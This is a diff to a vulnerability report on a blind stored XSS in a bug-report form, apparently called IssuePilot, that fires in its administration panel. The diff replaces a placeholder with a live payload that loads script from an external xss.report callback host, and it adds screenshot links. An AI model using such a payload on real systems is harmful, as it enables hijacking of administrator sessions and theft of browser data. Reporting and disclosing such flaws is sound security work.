@@ -15,43 +15,39 @@ The vulnerability is classified as Blind Stored XSS because execution occurs in 
 4. Access the administrative interface using an authorized test account.
 5. View the submitted report and verify the reported callback evidence.
 
-## POC (Proof of Concept)
-
-**Callback identifier:** `yash0801`
-
 **Payload Used:**
 
 ```html
-<!-- Insert your authorized lab test payload here -->
+'"><script src=https://xss.report/c/yash0801></script>
 ```
 
-### Screenshot 1 – Test Input in Primary Bug Report Fields
+## POC (Proof of Concept)
 
+### Screenshot 1 – Test Input in Bug Report Fields
 
+<img width="959" height="503" alt="image" src="https://github.com/user-attachments/assets/9d639ba5-3fe6-470a-b328-770bb2bb7716" />
+<img width="959" height="503" alt="image" src="https://github.com/user-attachments/assets/139c99ef-7e7d-4177-92e8-486f720a7892" />
 
-### Screenshot 2 – Test Input in Additional Report Fields
+### Screenshot 2 – Successful Bug Report Submission
 
+<img width="959" height="504" alt="image" src="https://github.com/user-attachments/assets/70b6859f-8745-4f1d-84b9-eb43475a5b05" />
 
+### Screenshot 3 – Administrative Test Account Login
 
-### Screenshot 3 – Successful Bug Report Submission
+<img width="959" height="503" alt="image" src="https://github.com/user-attachments/assets/820d386e-b9ba-4cdf-9dc5-eaa1ba0fbf14" />
 
+### Screenshot 4 – Stored Report Viewed in the Administration Panel
 
+<img width="959" height="505" alt="image" src="https://github.com/user-attachments/assets/023dd86a-2bd9-4557-92e4-29a4bf3ce252" />
+<img width="959" height="498" alt="image" src="https://github.com/user-attachments/assets/80c4e77d-04b1-4663-93e2-035dcfa1f647" />
 
-### Screenshot 4 – Administrative Test Account Login
+### Screenshot 5 – Callback Activity for the IssuePilot Report
 
+<img width="959" height="506" alt="image" src="https://github.com/user-attachments/assets/cd042e30-d5d8-45a8-aed7-5cf694dee0e3" />
 
+### Screenshot 6 – Recorded DOM and Browser Storage Evidence
 
-### Screenshot 5 – Stored Report Viewed in the Administration Panel
-
-
-
-### Screenshot 6 – Callback Activity for the IssuePilot Report
-
-
-
-### Screenshot 7 – Recorded DOM and Browser Storage Evidence
-
-
+<img width="959" height="500" alt="image" src="https://github.com/user-attachments/assets/1afc6ae3-086f-48ec-8d6e-783417939182" />
 
 ## Impact
 - Injected JavaScript may execute within an authenticated administrator's browser context.
